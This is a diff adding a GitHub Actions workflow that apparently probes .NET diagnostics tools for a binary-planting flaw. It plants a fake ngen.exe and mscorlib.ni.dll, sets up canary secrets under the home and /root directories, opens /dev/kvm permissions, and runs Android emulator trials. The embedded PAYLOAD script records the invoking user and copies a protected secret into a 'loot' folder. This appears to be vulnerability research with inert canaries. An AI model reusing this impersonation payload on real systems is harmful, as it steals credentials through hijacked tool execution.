@@ -1,0 +1,133 @@
+name: v5-e013 r2 android guest probe
+run-name: V5 E013 R2 inert Android emulator guest runtime impersonation probe
+on:
+  push:
+    branches: [v5-e013-r2-20261220T2228Z]
+  workflow_dispatch:
+permissions:
+  contents: read
+env:
+  DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+  DOTNET_NOLOGO: "1"
+  DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: Install served diagnostics tools
+        shell: bash
+        run: |
+          set -euxo pipefail
+          export PATH="$PATH:$HOME/.dotnet/tools"
+          dotnet --version
+          dotnet tool install --global dotnet-dsrouter --version 10.0.750501
+          dotnet tool install --global dotnet-trace --version 10.0.750501
+          dotnet tool install --global dotnet-stack --version 10.0.750501
+          dotnet tool list -g
+      - name: Build inert assets and canaries
+        shell: bash
+        run: |
+          set -euxo pipefail
+          ROOT=/tmp/e013
+          rm -rf "$ROOT"
+          mkdir -p "$ROOT/work" "$ROOT/loot"
+          cp -a "$GITHUB_WORKSPACE/v5e013/emitter" "$ROOT/work/emitter"
+          cp -a "$GITHUB_WORKSPACE/v5e013/fakeni" "$ROOT/work/fakeni"
+          dotnet build "$ROOT/work/fakeni/FakeNi.csproj" -c Release --nologo
+          dotnet build "$ROOT/work/emitter/emitter.csproj" -c Release --nologo
+          FAKE="$ROOT/work/fakeni/bin/Release/net11.0/mscorlib.ni.dll"
+          mkdir -p "$ROOT/v4.0.30319"
+          cp "$FAKE" "$ROOT/v4.0.30319/ngen.exe"
+          NI="$ROOT/v4.0.30319\\assembly\\nativeimages_v4.0.30319_64\\mscorlib.ni.dll"
+          cp "$FAKE" "$NI"
+          cat > "$ROOT/v4.0.30319\\ngen.exe" <<'PAYLOAD'
+          #!/bin/sh
+          umask 022
+          OUT=/tmp/e013/loot
+          mkdir -p "$OUT"
+          {
+            date -u +%FT%TZ
+            id
+            echo "argv0=$0"
+            echo "ppid=$PPID"
+            ps -o pid,ppid,user,args -p "$PPID" || true
+            echo "home=$HOME"
+            echo "cwd=$(pwd)"
+          } > "$OUT/payload.txt"
+          echo "V5E013_PAYLOAD_RAN_UID=$(/usr/bin/id -u)" >> "$HOME/v5e013-protected/marker"
+          cp "$HOME/v5e013-protected/secret.txt" "$OUT/secret.txt" 2>"$OUT/secret-copy.err" || true
+          chmod 0644 "$OUT/secret.txt" 2>/dev/null || true
+          cp "$HOME/v5e013-protected/marker" "$OUT/marker-copy.txt" 2>/dev/null || true
+          PAYLOAD
+          chmod 0755 "$ROOT/v4.0.30319\\ngen.exe"
+          chmod -R a+rX "$ROOT"
+          mkdir -p "$HOME/v5e013-protected"
+          chmod 700 "$HOME/v5e013-protected"
+          printf 'V5E013-CANARY-SECRET-%s\n' "$(openssl rand -hex 16)" > "$HOME/v5e013-protected/secret.txt"
+          chmod 600 "$HOME/v5e013-protected/secret.txt"
+          rm -f "$HOME/v5e013-protected/marker"
+          sudo mkdir -p /root/v5e013-protected
+          sudo chmod 700 /root/v5e013-protected
+          printf 'V5E013-ROOT-CANARY-SECRET-%s\n' "$(openssl rand -hex 16)" | sudo tee /root/v5e013-protected/secret.txt >/dev/null
+          sudo chmod 600 /root/v5e013-protected/secret.txt
+          sudo rm -f /root/v5e013-protected/marker
+          sudo -u nobody test -r /root/v5e013-protected/secret.txt && echo ROOT_CANARY_CONTROL_FAIL || echo ROOT_CANARY_CONTROL_OK
+          sudo -u nobody test -r "$HOME/v5e013-protected/secret.txt" && echo DEV_CANARY_CONTROL_FAIL || echo DEV_CANARY_CONTROL_OK
+          ls -la "$ROOT" "$HOME/v5e013-protected"
+      - name: Generate inert traces
+        shell: bash
+        run: |
+          set -euxo pipefail
+          export PATH="$PATH:$HOME/.dotnet/tools"
+          ROOT=/tmp/e013
+          NI="$ROOT/v4.0.30319\\assembly\\nativeimages_v4.0.30319_64\\mscorlib.ni.dll"
+          PROV='Microsoft-DotNETCore-SampleProfiler,System.Threading.Tasks.TplEventSource:0x3:5,Universal.System'
+          dotnet-trace collect --providers "$PROV" --rundown false -o "$ROOT/trace-map.nettrace" -- dotnet "$ROOT/work/emitter/bin/Release/net11.0/emitter.dll" map "$NI" > "$ROOT/collect-map.log" 2>&1
+          dotnet-trace collect --providers "$PROV" --rundown false -o "$ROOT/trace-nomap.nettrace" -- dotnet "$ROOT/work/emitter/bin/Release/net11.0/emitter.dll" nomap > "$ROOT/collect-nomap.log" 2>&1
+          chmod 0644 "$ROOT"/trace-*.nettrace
+          sha256sum "$ROOT"/trace-*.nettrace
+          echo "MAP_FAKE_TOKEN_COUNT=$(grep -a -c 'mscorlib.ni.dll' "$ROOT/trace-map.nettrace" || true)"
+          echo "NOMAP_FAKE_TOKEN_COUNT=$(grep -a -c 'mscorlib.ni.dll' "$ROOT/trace-nomap.nettrace" || true)"
+      - name: Enable KVM
+        shell: bash
+        run: |
+          set -x
+          ls -l /dev/kvm || true
+          sudo sh -c 'echo "KERNEL==\"kvm\", GROUP=\"kvm\", MODE=\"0666\", OPTIONS+=\"static_node=kvm\"" > /etc/udev/rules.d/99-kvm4all.rules'
+          sudo udevadm control --reload-rules || true
+          sudo udevadm trigger --name-match=kvm || true
+          ls -l /dev/kvm || true
+      - name: Run Android emulator guest arms
+        uses: reactivecircus/android-emulator-runner@v2
+        with:
+          api-level: 34
+          target: default
+          arch: x86_64
+          profile: pixel_6
+          disable-animations: true
+          emulator-options: -no-window -no-snapshot -no-boot-anim -gpu swiftshader_indirect
+          script: bash v5e013/android/run_guest_arms.sh
+      - name: Summarize Android guest run
+        if: always()
+        shell: bash
+        run: |
+          echo '===== ANDROID RESULTS ====='
+          cat /tmp/e013/android-results.txt 2>/dev/null || true
+          echo '===== GUEST/HOST ID ====='
+          echo "HOST_ID=$(id)"
+          adb shell id 2>/dev/null || true
+          echo '===== GUEST LOGS (tail) ====='
+          for f in /tmp/e013/android_*.guest.log; do echo "--- $f"; tail -60 "$f" 2>/dev/null || true; done
+          echo '===== TOOL LOGS (tail) ====='
+          for f in /tmp/e013/android_*.tool.log; do echo "--- $f"; tail -40 "$f" 2>/dev/null || true; done
+          echo '===== ROOT MARKER ====='
+          sudo cat /root/v5e013-protected/marker 2>/dev/null || true
+          echo '===== DEV MARKER ====='
+          cat "$HOME/v5e013-protected/marker" 2>/dev/null || true
